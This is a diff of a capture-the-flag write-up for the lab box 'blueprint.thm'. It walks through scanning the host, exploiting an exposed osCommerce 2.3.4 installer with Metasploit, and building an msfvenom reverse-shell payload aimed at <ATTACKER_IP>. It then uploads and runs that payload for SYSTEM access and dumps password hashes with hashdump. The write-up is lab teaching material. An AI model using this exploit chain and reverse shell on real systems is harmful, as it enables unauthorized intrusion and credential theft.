@@ -33,7 +33,7 @@ The observations in this case inform a review of directory identity and delegati
 
 ## Attack Chain Overview
 
-```
+```text
 Port Discovery (80, 443, 445, 3306, 8080, 49152+)
     
 HTTPS on 443  XAMPP  osCommerce 2.3.4
@@ -100,14 +100,14 @@ nmap -sVC -p53,80,88,135,139,443,445,3306,8080,49152,49153,49154,49160,49164,491
 
 Browsing `https://blueprint.thm/` reveals the default XAMPP dashboard. Content discovery finds an **osCommerce 2.3.4** deployment:
 
-```
+```text
 https://blueprint.thm/oscommerce-2.3.4/catalog/
 ```
 
 Key indicator: osCommerce 2.3.4 is known to be vulnerable when the `/install/` directory is left deployed.
 
 **Test for the vulnerable installer:**
-```
+```text
 https://blueprint.thm/oscommerce-2.3.4/catalog/install/index.php
 ```
 
@@ -127,7 +127,7 @@ There is a public Metasploit module that abuses the exposed installer to write P
 msfconsole
 ```
 
-```
+```bash
 use exploit/multi/http/oscommerce_installer_unauth_code_exec
 set RHOSTS blueprint.thm
 set RPORT 443
@@ -152,7 +152,7 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=3333 -f ex
 
 Prepare a second handler:
 
-```
+```bash
 msfconsole -q
 use exploit/multi/handler
 set PAYLOAD windows/meterpreter/reverse_tcp
@@ -165,7 +165,7 @@ run
 
 From the first (unstable) session:
 
-```
+```text
 upload shell.exe C:\\Windows\\Temp\\shell.exe
 execute -f C:\\Windows\\Temp\\shell.exe -H
 ```
@@ -178,7 +178,7 @@ The second handler catches a stable Meterpreter session as **SYSTEM**.
 
 Verify privileges:
 
-```
+```text
 meterpreter > getuid
 Server username: NT AUTHORITY\SYSTEM
 ```
@@ -193,12 +193,12 @@ Drop to a Windows shell only when needed (`shell`) — staying in Meterpreter gi
 
 From the stable Meterpreter session:
 
-```
+```text
 meterpreter > hashdump
 ```
 
 **Result (sample):**
-```
+```text
 Administrator:500:aad3b435b51404eeaad3b435b51404ee:<REDACTED_NT>:::
 Guest:501:aad3b435b51404eeaad3b435b51404ee:<REDACTED_NT>:::
 Lab:1000:aad3b435b51404eeaad3b435b51404ee:30e87bf999828446a1c1209ddde4c450:::
@@ -224,7 +224,7 @@ The password cracks quickly — it is a rockyou-range password.
 
 With SYSTEM shell already established, the flag is readable directly:
 
-```
+```text
 meterpreter > cat "C:\\Users\\Administrator\\Desktop\\root.txt"
 ```
 
